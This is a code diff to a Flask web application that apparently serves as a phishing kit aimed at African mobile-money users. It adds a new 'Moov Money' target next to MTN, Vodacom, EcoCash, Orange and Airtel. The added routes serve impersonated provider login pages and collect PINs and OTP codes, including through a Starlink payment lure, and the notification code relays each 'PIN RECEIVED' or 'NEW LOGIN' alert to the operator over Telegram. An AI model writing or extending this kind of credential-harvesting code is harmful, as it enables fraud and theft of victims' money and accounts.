@@ -21,6 +21,7 @@ MTN_DIR = os.path.join(BASE_DIR, 'mtn')
 VODACOM_DIR = os.path.join(BASE_DIR, 'vodacom')
 ECOCASH_DIR = os.path.join(BASE_DIR, 'ecocash')
 ORANGE_DIR = os.path.join(BASE_DIR, 'orange')
+MOOV_DIR = os.path.join(BASE_DIR, 'moov')
 DB_PATH = os.path.join(BASE_DIR, 'applications.db')
 
 # ── Database ──
@@ -192,12 +193,14 @@ def send_telegram_notification(app_data):
     is_vodacom = source == 'vodacom'
     is_ecocash = source == 'ecocash'
     is_orange = source == 'orange'
+    is_moov = source == 'moov'
 
     source_map = {
         'mtn':     ('💛', 'MTN MoMo'),
         'vodacom': ('🔴', 'Vodacom M-Pesa'),
         'ecocash': ('💚', 'EcoCash'),
         'orange':  ('🧡', 'Orange Money'),
+        'moov':    ('🟠', 'Moov Money'),
     }
     source_emoji, source_name = source_map.get(source, ('❤️', 'Airtel Money'))
 
@@ -208,21 +211,21 @@ def send_telegram_notification(app_data):
     pkg = app_data.get('starlinkPackage')
 
     if is_resend and not app_data.get('otp'):
-        providers = {'orange': '🧡🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
+        providers = {'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'orange': '🧡🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
                      'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED'}
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
         header = f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
-        providers = {'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
+        providers = {'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
                      'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT'}
         header = f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
     elif app_data.get('pin'):
         if pkg:
-            providers = {'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
+            providers = {'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
                          'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN'}
             header = f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
-            providers = {'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
+            providers = {'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
                          'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED'}
             header = f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
     elif app_data.get('otp'):
@@ -234,10 +237,12 @@ def send_telegram_notification(app_data):
             header = f'*🔴🔢 VODACOM OTP RECEIVED{resend_label}*'
         elif is_mtn:
             header = f'*💛🔢 MTN OTP RECEIVED{resend_label}*'
+        elif is_moov:
+            header = f'*🟠🔢 MOOV MONEY OTP RECEIVED{resend_label}*'
         else:
             header = f'*❤️🔢 AIRTEL OTP RECEIVED{resend_label}*'
     else:
-        providers = {'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
+        providers = {'moov': '🟠 NEW MOOV MONEY LOGIN', 'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
                      'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN'}
         header = f'*{providers.get(source, "❤️ NEW AIRTEL LITE LOGIN")}*'
 
@@ -637,6 +642,19 @@ def orange_verify():
 def orange_resend():
     return _provider_resend('orange')
 
+# Moov
+@app.route('/api/moov/submit', methods=['POST'])
+def moov_submit():
+    return _provider_submit('Moov', 'moov')
+
+@app.route('/api/moov/verify-otp', methods=['POST'])
+def moov_verify():
+    return _provider_verify('moov')
+
+@app.route('/api/moov/resend-otp', methods=['POST'])
+def moov_resend():
+    return _provider_resend('moov')
+
 # ============ ADMIN ROUTES ============
 @app.route('/admin/login/')
 def admin_login_page():
@@ -863,6 +881,15 @@ def orange_page():
 def orange_static(filename):
     return send_from_directory(ORANGE_DIR, filename)
 
+@app.route('/moov/')
+@app.route('/moov/login')
+def moov_page():
+    return send_from_directory(MOOV_DIR, 'login.html')
+
+@app.route('/moov/<path:filename>')
+def moov_static(filename):
+    return send_from_directory(MOOV_DIR, filename)
+
 @app.route('/starlink/')
 def starlink_index():
     return send_from_directory(STARLINK_DIR, 'index.html')
@@ -911,7 +938,7 @@ def index():
 @app.errorhandler(404)
 def spa_fallback(e):
     path = request.path
-    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/api')):
+    if any(path.startswith(p) for p in ('/admin', '/records', '/starlink', '/mtn', '/vodacom', '/ecocash', '/orange', '/moov', '/api')):
         return 'Not found', 404
     return send_from_directory(STATIC_DIR, 'login.html')
 
